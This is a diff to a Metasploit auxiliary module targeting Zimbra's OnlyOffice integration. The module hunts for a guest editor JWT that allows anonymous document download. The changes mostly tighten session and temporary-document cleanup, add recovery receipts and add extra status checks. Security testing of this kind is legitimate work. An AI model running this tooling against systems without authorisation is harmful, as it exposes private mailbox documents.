@@ -68,10 +68,10 @@ class MetasploitModule < Msf::Auxiliary
       return Exploit::CheckCode::Detected('An existing public document yielded an anonymous OnlyOffice download capability')
     end
 
-    authentication = authenticate
-    return Exploit::CheckCode::Unknown(display(authentication[:reason])) unless authentication[:status] == :success
-
     begin
+      authentication = authenticate
+      return Exploit::CheckCode::Unknown(display(authentication[:reason])) unless authentication[:status] == :success
+
       info = zimbra_get_info(authentication[:token])
       return Exploit::CheckCode::Unknown(display(info[:reason])) unless info[:status] == :success
 
@@ -85,7 +85,7 @@ class MetasploitModule < Msf::Auxiliary
 
       Exploit::CheckCode::Detected('The authenticated OnlyOffice editor route is registered')
     ensure
-      end_session(authentication[:token])
+      cleanup_owned_state
     end
   end
 
@@ -145,6 +145,10 @@ class MetasploitModule < Msf::Auxiliary
     result = zimbra_authenticate(datastore['USERNAME'], datastore['PASSWORD'])
     return result unless result[:status] == :success
 
+    @cleanup_target = target_context
+    @auth_token = result[:token]
+    @session_account = datastore['USERNAME']
+    @session_created_at = Time.now.utc.iso8601
     service = report_soap_service(nil)
     service_data = { origin_type: :service, address: rhost, port: rport, service_name: 'zimbra-soap', protocol: 'tcp', access_level: 'user' }
     service_data[:service_id] = service.id if service
@@ -164,6 +168,16 @@ class MetasploitModule < Msf::Auxiliary
 
     report_soap_service(info[:version])
     @owned_document = { name: "#{Rex::Text.rand_text_hex(24).downcase}.docx", data: zimbra_onlyoffice_docx(Rex::Text.rand_text_alphanumeric(32)) }
+    receipt = zimbra_onlyoffice_document_recovery_record(@owned_document, account: info[:name], account_uuid: info[:id])
+    begin
+      @document_receipt = zimbra_store_loot('zimbra.onlyoffice.document.recovery', 'application/json', rhost, JSON.pretty_generate(receipt), 'zimbra-onlyoffice-document-recovery.json', 'OnlyOffice temporary-document recovery', @onlyoffice_service)
+    rescue IOError, SystemCallError => e
+      elog('Could not save the OnlyOffice document recovery receipt', error: e)
+      return { status: :bad_config, reason: 'Could not save the document recovery receipt; no upload was attempted' }
+    end
+    return { status: :bad_config, reason: 'The document recovery receipt was not saved; no upload was attempted' } if @document_receipt.blank?
+
+    print_status("Temporary-document recovery receipt saved to #{@document_receipt}")
     created = zimbra_onlyoffice_create_document(@auth_token, state: @owned_document)
     return created unless created[:status] == :success
 
@@ -186,6 +200,8 @@ class MetasploitModule < Msf::Auxiliary
                end
     locators.each do |locator|
       editor = zimbra_onlyoffice_editor_context(locator)
+      return editor unless %i[success not_found no_access].include?(editor[:status])
+
       return editor if editor[:status] == :success && editor[:user_id] == PUBLIC_ZID && download_allowed?(editor)
     end
     { status: :no_access, reason: 'No selected public document yielded a usable guest editor JWT' }
@@ -206,7 +222,8 @@ class MetasploitModule < Msf::Auxiliary
     if @auth_token && @owned_document
       result = zimbra_onlyoffice_remove_document(@auth_token, state: @owned_document)
       unless result[:status] == :success
-        print_warning("Temporary Briefcase document #{display(@owned_document[:name])} requires cleanup: #{display(result[:reason])}")
+        print_warning("Temporary Briefcase document #{display(@owned_document[:name])} (item #{display(@owned_document[:id] || 'unknown')}) requires cleanup: #{display(result[:reason])}")
+        print_warning("Settle the previous run using recovery receipt #{display(@document_receipt)} before starting another invocation") if @document_receipt
         return false
       end
       print_status("Deleted temporary Briefcase document #{result[:id]}") if result[:id]
@@ -214,6 +231,9 @@ class MetasploitModule < Msf::Auxiliary
     end
     @auth_token = nil if @auth_token && end_session(@auth_token)
     @cleanup_target = nil unless @auth_token || @owned_document
+    if @cleanup_target.nil?
+      @session_account = @session_created_at = @document_receipt = nil
+    end
     @cleanup_target.nil?
   end
 
@@ -221,7 +241,8 @@ class MetasploitModule < Msf::Auxiliary
     result = zimbra_onlyoffice_end_session(token)
     return true if result[:status] == :success
 
-    print_warning("Mailbox session cleanup: #{display(result[:reason])}")
+    print_warning("Mailbox session cleanup for #{display(@session_account)} (created #{display(@session_created_at)}): #{display(result[:reason])}")
+    print_warning('If cleanup remains unresolved, revoke that session through supported account or administrator controls, or allow it to expire')
     false
   end
 
